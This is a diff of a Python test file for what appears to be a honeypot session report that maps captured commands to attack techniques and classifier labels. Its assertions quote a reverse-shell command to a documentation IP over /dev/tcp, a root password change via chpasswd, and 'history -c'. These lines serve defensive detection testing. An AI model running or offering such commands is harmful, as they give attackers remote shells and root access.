@@ -37,9 +37,11 @@ def test_the_pdf_has_the_section_with_techniques_sources_and_unexplained_command
     _, s = world(tmp_path, CMDS)
     s.generate("t0")
     text = pdf_text(tmp_path)
-    assert REPORT_VERSION == "cdp-report-v4" and "Attack Techniques" in text
-    assert "T1059.004 Unix Shell: reverse shell" in text and "critical" in text and "#5" in text
-    assert "Labels by source" in text and "technique rules only" in text
+    assert REPORT_VERSION == "cdp-report-v5" and "Attack Techniques" in text
+    assert "T1059.004 Unix Shell: reverse shell" in text and "critical" in text
+    assert "#5 bash -i >& /dev/tcp/198.51.100.7/4444 0>&1" in text            # D-428: the command itself, not only its number
+    assert "#6 echo 'root:[redacted]' | chpasswd" in text                      # masked exactly as in the commands table
+    assert "Hybrid result: labels by source" in text and "technique rules only" in text
     assert "Commands no rule explains: #7." in text
     assert "Zq9Secret" not in text and "cdp-detect-v1@sha256:" in text
     assert text.index("What the Classifier Said") < text.index("Attack Techniques") < text.index("Containment")
@@ -58,3 +60,34 @@ def test_content_built_before_v4_still_renders_without_the_section(tmp_path):
     doc = report_doc.build(c)
     assert doc.blocks and all(title != "Attack Techniques" for _, _, title, _ in doc.toc)
     assert "detection_note" in report_doc.TEXT and any(t.startswith("Techniques.") for t, _ in report_doc.TEXT["limits"])
+
+
+def test_v5_shows_the_classification_over_time_with_both_sides(tmp_path):
+    """D-428: every classification step, the classifier's labels next to what the technique rules found on the same
+    non-empty commands; unchanged steps are one row."""
+    conn, s = world(tmp_path, ["uname -a", "", "whoami", "history -c"])
+    for n, (trigger, labels, at) in enumerate([("display", ["Discovery"], "09:00:03"), ("display", ["Discovery"], "09:00:05"),
+                                               ("close", ["Defense Evasion", "Discovery"], "09:01:00")], 1):
+        conn.execute("INSERT INTO predictions (classification_id, session_id, command_count, trigger, method, status, "
+                     "predicted_labels, result_json, created_at) VALUES (?,?,?,?,?,?,?,?,?)",
+                     (f"c{n}", "t0", n, trigger, "distilbert", "ok", json.dumps(labels), "{}", f"2026-12-02T{at}.000000Z"))
+    conn.commit()
+    c = s.content("t0", "x")
+    assert [h["rule_labels"] for h in c["classification_history"]] == [["Discovery"], ["Discovery"],
+                                                                         ["Defense Evasion", "Discovery"]]
+    assert c["classification"]["rule_labels"] == ["Defense Evasion", "Discovery"]
+    assert report_doc.step_rows(c["classification_history"]) == [
+        ("1 to 2 commands", "live update", "Discovery", "Discovery"),
+        ("3 commands", "session closed", "Defense Evasion, Discovery", "Defense Evasion, Discovery")]
+    s.generate("t0")
+    text = pdf_text(tmp_path)
+    assert "Classification over time" in text and "1 to 2 commands" in text and "Technique rules, same commands" in text
+    assert "the technique rules found Defense Evasion, Discovery" in text
+    assert text.index("Hybrid result") < text.index("Classification over time") < text.rindex("Attack Techniques")
+
+
+def test_technique_commands_are_shortened_and_counted():
+    cmds = [{"n": i, "text": t} for i, t in enumerate(["a", "b " * 40, "c", "d"], 1)]
+    out = report_doc.technique_commands([1, 2, 3, 4], cmds)
+    assert out.startswith("#1 a; #2 b b") and "...; #3 c; and 1 more" in out
+    assert report_doc.technique_commands([401], cmds) == "#401"                 # beyond the listed commands: number only
